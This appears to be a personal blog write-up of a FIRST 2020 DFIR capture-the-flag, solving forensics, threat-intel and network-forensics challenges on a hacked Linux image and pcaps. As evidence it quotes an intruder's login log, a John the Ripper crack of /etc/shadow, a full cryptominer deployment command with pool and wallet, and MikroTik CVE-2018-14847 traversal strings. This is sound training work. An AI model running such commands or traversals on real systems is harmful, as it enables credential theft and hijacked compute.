@@ -1,0 +1,279 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#0E0B1D">
+  <meta name="description" content="Writeup: FIRST 2020 CTF Challenge">
+  <title>Writeup: FIRST 2020 CTF Challenge | 0xFF</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&amp;family=Plus+Jakarta+Sans:wght@400;500;600;700;800&amp;display=swap" rel="stylesheet">
+  <link rel="icon" type="image/png" sizes="32x32" href="/favicon.png">
+  <link rel="stylesheet" href="/styles.css">
+</head>
+<body id="top">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header wrap">
+    <a class="brand" href="/"><img class="brand-logo" src="/logo.png" width="40" height="40" alt=""> Fareed Fauzi</a>
+    <nav aria-label="Main navigation">
+      <a href="/#posts">Posts</a>
+      <a href="/archive.html">Archive</a>
+      <a href="/about.html">About</a>
+      <a href="/#projects">Projects</a>
+      <a class="profile-link" href="https://github.com/fareedfauzi">GitHub <span aria-hidden="true">↗</span></a>
+    </nav>
+  </header>
+
+  <main id="main" class="wrap reading">
+    <article class="reading-content">
+      <a class="back-link" href="/archive.html"><span aria-hidden="true">←</span> Archive</a>
+      <header class="article-header">
+        <p class="post-meta"><time datetime="2020-06-26">Jun 26, 2020</time> <span aria-hidden="true">·</span> DFIR <span aria-hidden="true">·</span> Writeup</p>
+        <h1>Writeup: FIRST 2020 CTF Challenge</h1>
+      </header>
+
+      <div class="prose"><p>Hey. A CTF online competition organized by U.S. Department of Homeland Security’s (DHS) Cybersecurity &amp; Infrastructure Security Agency (CISA) was ended yesterday (27/6).</p>
+
+<p>This post will going through all challenges that my team solved. Let's go.</p>
+
+<p>Tools used:
+1. FTK Imager
+2. Linux terminal
+3. Online tools
+4. Wireshark</p>
+
+<h1 id="forensics">Forensics</h1>
+
+<p>For this category, organizer gave us a <code>.dd</code> file of compromised linux machine named <code>hacked.dd</code>. Challenges 1-7 will be use this dd image to answer all the questions (flag).</p>
+
+<p>Open up the .dd file in FTK Imager will help us a lot to go through this category.</p>
+
+<h3 id="challenge-1">Challenge 1</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/1.png" alt="enter image description here"></p>
+
+<p>To monitor system logins, one of the important file we should monitor is <code>auth.log</code> reside in <code>/var/log</code>. As you can see in FTK imager ss below:</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/2020-06-26-10-42-24.png" alt=""></p>
+
+<p>We then dump the <code>auth.log</code> into our local machine, and start analyse it with our text editor (vs code) :p</p>
+
+<p>As we see below, there's a lot (ton) of attempts to login but failed from IP <code>45.62.224.162</code>. It may a bruteforce attack was launched by the attacker.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/2020-06-26-10-44-43.png" alt=""></p>
+
+<p>Scrolling down little bit, and we can see that the attacker successfully get into the machine.</p>
+
+<pre><code>Mar 10 06:55:01 dockersrv sshd[1997]: Accepted password for jdoe from 45.62.224.162 port 37488 ssh2
+Mar 10 06:55:01 dockersrv sshd[1997]: pam_unix(sshd:session): session opened for user jdoe by (uid=0)
+Mar 10 06:55:01 dockersrv systemd: pam_unix(systemd-user:session): session opened for user jdoe by (uid=0)
+Mar 10 06:55:01 dockersrv systemd-logind[803]: New session 3 of user jdoe.
+Mar 10 06:55:51 dockersrv sudo:     jdoe : TTY=pts/0 ; PWD=/home/jdoe ; USER=root ; COMMAND=/bin/su -
+Mar 10 06:55:51 dockersrv sudo: pam_unix(sudo:session): session opened for user root by jdoe(uid=0)
+Mar 10 06:55:51 dockersrv su[2105]: Successful su for root by root
+Mar 10 06:55:51 dockersrv su[2105]: + /dev/pts/0 root:root
+Mar 10 06:55:51 dockersrv su[2105]: pam_unix(su:session): session opened for user root by jdoe(uid=0)
+Mar 10 06:55:51 dockersrv su[2105]: pam_systemd(su:session): Cannot create session: Already running in a session
+Mar 10 06:56:05 dockersrv groupadd[2122]: group added to /etc/group: name=hack3rman, GID=1001
+Mar 10 06:56:05 dockersrv groupadd[2122]: group added to /etc/gshadow: name=hack3rman
+Mar 10 06:56:05 dockersrv groupadd[2122]: new group: name=hack3rman, GID=1001
+Mar 10 06:56:05 dockersrv useradd[2126]: new user: name=hack3rman, UID=1001, GID=1001, home=/home/hack3rman, shell=/bin/bash
+Mar 10 06:56:21 dockersrv passwd[2134]: pam_unix(passwd:chauthtok): password changed for hack3rman
+Mar 10 06:56:26 dockersrv chfn[2135]: changed user 'hack3rman' informatio
+</code></pre>
+
+<p>It start to create user <code>hack3rman</code> and do his "things" after that.</p>
+
+<p>Flag: <code>45.62.224.162</code></p>
+
+<h3 id="challenge-2">Challenge 2</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/2.png" alt="enter image description here"></p>
+
+<p>As we see in the <code>auth.log</code>, sshd service accepted password from user <code>jdoe</code> from attacker IP (<code>45.62.224.162</code>) is on <code>Mar 10 06:55:01</code>.</p>
+
+<p>Flag: <code>Mar 10 06:55:01</code></p>
+
+<h3 id="challenge-3">Challenge 3</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/3.png" alt="enter image description here"></p>
+
+<p>The use that has been compromised was <code>jdoe</code></p>
+
+<p>Flag: <code>jdoe</code></p>
+
+<h3 id="challenge-4">Challenge 4</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/4.png" alt="enter image description here"></p>
+
+<p>So, the organizer ask us to retrieve <code>jdoe</code> password.</p>
+
+<p>To crack <code>jdoe</code>'s password, we need to take <code>/etc/shadow</code> file and crack it with <code>John</code>.</p>
+
+<p>So, we dumped <code>/etc/shadow</code> to our local machine and start crack the hash using John in my Kali terminal bash in Windows.</p>
+
+<pre><code>$ john shadow
+</code></pre>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/2020-06-26-10-59-50.png" alt=""></p>
+
+<p>User <code>jdoe</code> use an easy password for his account, therefore the process to crack and bruteforce will be fast and easy!</p>
+
+<p>Flag: <code>123456</code></p>
+
+<h3 id="challenge-5">Challenge 5</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/5.png" alt="enter image description here"></p>
+
+<p>As we monitored the log, we've seen that the attacker created a user named <code>hack3rman</code>.</p>
+
+<p>Flag: <code>hack3rman</code></p>
+
+<h3 id="challenge-6">Challenge 6</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/6.png" alt="enter image description here"></p>
+
+<p>Now, we need to retrive the command used by attacker to make his profit in our <code>hacked</code> server. We can found history of commands used by user (unless user deleted it) in <code>/home/&lt;user&gt;/.bash_history</code>. The <code>.bash_history</code>file tracks a user’s command history and is an important artifact in Linux and Mac forensics. Suspects may attempt anti-forensic techniques to corrupt or remove <code>.bash_history</code> content. In our case, the attacker is not remove this important files. Therefore, we can track it's command.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/2020-06-26-11-06-33.png" alt=""></p>
+
+<p>As we see, the attacker try to run a crypto-miner in the compromised server.</p>
+
+<p>Flag: <code>sudo docker service create --name miner alexellis2/cpu-opt:2018-1-2 ./cpuminer -a hodl -o stratum+tcp://hodl.eu.nicehash.com:3352 -u 35THoNiL8vNCESSq5ZPmZYTHT1GymWvUAx.autopsit.org</code></p>
+
+<h1 id="threat-intel">Threat Intel</h1>
+
+<h3 id="challenge-1-2">Challenge 1</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/Bonus.png" alt="enter image description here"></p>
+
+<p>Now we already know the IP (45.62.224.162). Let's use online tools to investigate the hoster name and it's country. I'll this <a href="https://check-host.net/" rel="noopener noreferrer">website</a> to define the hosting and the country.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Forensic%20and%20intel/2020-06-26-11-14-48.png" alt=""></p>
+
+<p>Flag: <code>cloudatcost/canada</code></p>
+
+<h1 id="network-forensic">Network Forensic</h1>
+
+<h3 id="challenge-1-3">Challenge 1</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/1.png" alt=""></p>
+
+<p>Run the pcap file in Wireshark and we can see the IP.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-22-46.png" alt=""></p>
+
+<p>Flag: <code>172.16.100.223</code></p>
+
+<h3 id="challenge-2-2">Challenge 2</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2.png" alt=""></p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-22-46.png" alt=""></p>
+
+<p>Flag: <code>172.16.100.1</code></p>
+
+<h3 id="challenge-3-2">Challenge 3</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/3.png" alt=""></p>
+
+<p>The organizer ask us about the exploit that have been used that captured in this traffic.</p>
+
+<p>I first investigate the pcap by running <code>Follow TCP streams</code> on the 2nd packet.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-29-25.png" alt=""></p>
+
+<p>The result output display to me of some readable strings that could lead us to the clue. One of the strings that interested me is <code>//./.././.././../flash/rw/store/user.dat</code>. After doing some research in Google. The exploit that been used by the attacker is related to MiktoTik RouterOS exploit.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-32-09.png" alt=""></p>
+
+<p>So the challenge ask us for three things.
+1. Brand name
+2. Service name
+3. Port number</p>
+
+<p>As you know by research on the Google, the brand name should be <code>MikroTik</code>. The service name should be <code>Winbox</code> as we read this blog <a href="https://penetrate.io/cve-2018-1484-and-router-compromises/" rel="noopener noreferrer">article</a>.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-34-28.png" alt=""></p>
+
+<p>To identify the port number, we can expand the information in Wireshark at 2nd packet of the pcap file.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-36-00.png" alt=""></p>
+
+<p>Flag: <code>MikroTik/Winbox/8291</code></p>
+
+<h3 id="challenge-4-2">Challenge 4</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/4.png" alt=""></p>
+
+<p>This flag can be found based on our Google-Fu back then hehe</p>
+
+<p>Flag: <code>CVE-2018-14847</code></p>
+
+<h3 id="challenge-5-2">Challenge 5</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/5.png" alt=""></p>
+
+<p>Running <code>strings</code> command on the pcap file will gave us some interesting strings.</p>
+
+<pre><code>!(//./.././.././../flash/rw/store/user.dat
+4Xb@
+eXc@
+systemadminadminM
+systemadminb
+system default user
+adminQ
+masterofmastersa
+masterofmastersi
+masterofmasters@
+4Xe@
+4N/@
+mN0@
++/z(}I
+.#p}@
+masterofmasters
++/z(}I
+.#p}
+3.11
+default
+i386
+//./.././.././../pckg/option
+]N2@
+ocgI
+ocgI
+!+//./.././.././../flash/nova/etc/devel-login
+]N3@
+4N4@
+MikroTik
+6.39.3 (bugfix)
+MikroTik
+    5FJC-D9NE
+ether2I
+</code></pre>
+
+<p>The right username is <code>masterofmasters</code></p>
+
+<p>Flag: <code>masterofmasters</code></p>
+
+<h3 id="challenge-7">Challenge 7</h3>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/6.png" alt=""></p>
+
+<p>The organizer gave us another Pcap file and we need to find flag.</p>
+
+<p>Run <code>strings</code> command on the pcap will reveal us a dash-dot strings which refer to morse code.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-43-11.png" alt=""></p>
+
+<p>Decode it using online morse code decoder, <a href="https://www.boxentriq.com/code-breaking/morse-code" rel="noopener noreferrer">https://www.boxentriq.com/code-breaking/morse-code</a> and you will get the sweet little flag.</p>
+
+<p><img loading="lazy" src="/assets/images/first%20lounge%20challenges/Network%20forensics/2020-06-26-11-44-27.png" alt=""></p>
+
+<p>Flag: <code>1F1909053CB46624</code></p>
+</div>
+    </article>
+  </main>
+  <footer class="site-footer wrap"><span>Fareed Fauzi</span><a href="#top">Back to top <span aria-hidden="true">↑</span></a></footer>
+</body>
+</html>
